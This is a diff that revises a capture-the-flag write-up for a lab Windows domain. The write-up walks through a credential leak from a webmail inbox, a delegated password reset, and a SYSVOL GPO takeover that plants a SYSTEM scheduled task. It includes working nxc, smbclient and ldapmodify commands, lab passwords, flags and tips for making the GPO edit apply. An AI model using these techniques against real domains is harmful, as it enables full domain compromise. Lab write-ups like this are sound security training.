@@ -1,6 +1,8 @@
-## The box
+![cover](images/oathvault/cover.jpg)
 
-oathvault is a medium Windows machine, a small domain with a webmail server on port 10000 and a domain controller behind it. The chain is a credential leak from an inbox, a delegated password reset, and a full GPO takeover through SYSVOL. This is the cleanest active directory attack path in the competition. 50 points, both flags.
+## Overview
+
+oathvault is a medium Windows machine, 50 points, both flags. A small domain with a webmail server on port 10000 and a domain controller behind it. The chain is a credential leak from an inbox, a delegated password reset, and a full GPO takeover through SYSVOL. This is the cleanest active directory attack path in the competition.
 
 ## Recon
 
@@ -15,11 +17,17 @@ PORT     STATE SERVICE
 445/tcp  open  microsoft-ds
 5985/tcp open  wsman
 10000/tcp open snet-sensor-mgmt
+$ nxc smb 10.10.112.28
+SMB 10.10.112.28 445 OATHVAULT-DC [*] Windows Server 2022 Build 20348 (name:OATHVAULT-DC) (domain:oathvault.ulfr)
+$ curl -s http://10.10.112.28:10000/ | grep -o "<title>[^<]*"
+<title>Oathvault Mail</title>
 ```
 
-## Webmail and the first account
+Port 10000 runs Usermin webmail for the domain, and the DC sits behind the rest of the port set.
 
-Usermin webmail on port 10000 takes domain accounts. The administrator account on the webmail box has a guessable password for the lab, admin / Oathvault, and the inbox there contains the handover mail every admin writes before going on leave. It leaks the support account:
+## Foothold: webmail and the first account
+
+The administrator account on the webmail box has a guessable password for the lab, admin / Oathvault, and the inbox there contains the handover mail every admin writes before going on leave. It leaks the support account:
 
 ```bash
 mira.owusu / Mira-Cache-2026!
@@ -32,13 +40,14 @@ That account is in Remote Management Users, so WinRM works with it, and the hand
 ```bash
 $ nxc winrm 10.10.112.28 -u mira.owusu -p 'Mira-Cache-2026!'
 WINRM 10.10.112.28 5985 DC01 [+] oathvault.ulfr\mira.owusu (Pwn3d!)
-$ smbclient //10.10.112.28/handover -U mira.owusu -c 'get user.txt'
+$ smbclient //10.10.112.28/handover -U mira.owusu -c 'ls; get user.txt'
+user.txt    A   30  Mon Dec 14 04:11:01 2026
 nestcon{user_4f1a8251849618ab}
 ```
 
-## Helpdesk rights, resetting a service account's password
+## Enumeration: BloodHound and the delegated edge
 
-BloodHound from mira shows a single useful edge: mira is in Helpdesk, and Helpdesk holds User-Force-Change-Password on svc_policy. No interaction with the victim is needed, an ADSI DirectorySearcher lookup plus SetPassword does it directly:
+BloodHound from mira shows a single useful edge: mira is in Helpdesk, and Helpdesk holds User-Force-Change-Password on svc_policy. svc_policy sits in Policy-Operators, and Policy-Operators has GenericWrite on the GPO linked to the Domain Controllers OU:
 
 ```bash
 $ nxc winrm 10.10.112.28 -u mira.owusu -p 'Mira-Cache-2026!' -X \
@@ -48,9 +57,11 @@ $ nxc smb 10.10.112.28 -u svc_policy -p 'SvcPol-Wulf#2026!'
 SMB 10.10.112.28 445 DC01 [+] oathvault.ulfr\svc_policy:SvcPol-Wulf#2026!
 ```
 
-## Policy Operators, GPO takeover
+No interaction with the victim is needed, an ADSI DirectorySearcher lookup plus SetPassword does it directly.
 
-svc_policy is in Policy-Operators, and that group has GenericWrite on the GPO linked to the Domain Controllers OU. Editing a GPO through SYSVOL plus LDAP is the whole attack. The planted ScheduledTasks.xml registers an ImmediateTaskV2 that runs as SYSTEM:
+## Privilege escalation: GPO takeover
+
+Editing a GPO through SYSVOL plus LDAP is the whole attack. The planted ScheduledTasks.xml registers an ImmediateTaskV2 that runs as SYSTEM:
 
 ```bash
 <?xml version="1.0" encoding="utf-16"?>
@@ -120,7 +131,7 @@ Plant the XML in the GPO's Machine\Preferences\ScheduledTasks directory, drop th
 
 ```bash
 $ smbclient //10.10.112.28/SYSVOL -U svc_policy \
-  -c 'cd oathvault.ulfr\Policies\{15ACD939-...}\Machine\Preferences\ScheduledTasks; put ScheduledTasks.xml'
+  -c 'cd oathvault.ulfr\Policies\{15ACD939-...}\Machine; mkdir Preferences; cd Preferences; mkdir ScheduledTasks; cd ScheduledTasks; put ScheduledTasks.xml'
 $ smbclient //10.10.112.28/SYSVOL -U svc_policy \
   -c 'cd oathvault.ulfr\Policies\{15ACD939-...}; put GPT.INI'
 $ ldapmodify -x -H ldap://10.10.112.28 -D svc_policy@oathvault.ulfr -w '...' -f mod.ldif
@@ -144,10 +155,4 @@ user  nestcon{user_4f1a8251849618ab}
 root  nestcon{Root_f75eb6a5c4851355}
 ```
 
-Three details made this reliable: use an ImmediateTaskV2 with the {9756B581-76EC-4169-9AFC-0CA8D43ADB5F} clsid for the task element, keep %LocalTimeXmlEx% in the trigger boundaries so the CSE resolves the task to now, and bump GPT.INI version and the LDAP versionNumber together, or the DC decides nothing changed and skips your edit. The XML file itself must be UTF-16 with the matching declaration.
-
-## Custom PoCs used in this writeup
-
-- [poc/oathvault/GPT.INI](poc/oathvault/GPT.INI)
-- [poc/oathvault/ScheduledTasks.xml](poc/oathvault/ScheduledTasks.xml)
-- [poc/oathvault/mod.ldif](poc/oathvault/mod.ldif)
+Three details made this reliable: use an ImmediateTaskV2 with the {9756B581-76EC-4169-9AFC-0CA8D43ADB5F} clsid for the task element, keep %LocalTimeXmlEx% in the trigger boundaries so the CSE resolves the task to now, and bump GPT.INI version and the LDAP versionNumber together, or the DC decides nothing changed and skips your edit. The XML file itself must be UTF-16 with the matching declaration, and on a fresh spawn the svc_policy password reset is the first step, its original password does not work.
